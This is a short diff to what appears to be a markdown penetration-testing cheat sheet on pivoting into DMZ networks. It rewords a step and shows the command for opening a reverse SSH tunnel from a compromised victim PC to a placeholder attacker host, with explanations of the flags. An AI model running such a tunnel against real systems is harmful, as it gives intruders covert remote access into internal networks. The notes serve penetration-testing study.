@@ -4,8 +4,8 @@
 * Attacker traffics ====> port 8080 of attacker =====> SSH reverse shell =======> auto-select port in victim PC (based on application protocol).
 
 ## Connect to DMZ networks via compromised DMZ PC
-Create reverse SSH tunnel from compromised DMZ PC to attacker PC
-* In victim DZM PC: `ssh -f -N root@attacker-ip -R 2222:127.0.0.1:22`
+**In victim DZM PC**, to create reverse SSH tunnel from compromised DMZ PC to attacker PC
+* `ssh -f -N root@attacker-ip -R 2222:127.0.0.1:22`
 * -f: To run in background
 * -N: Do not execute remote command. For port forwarding.
 8 -R: Reverse
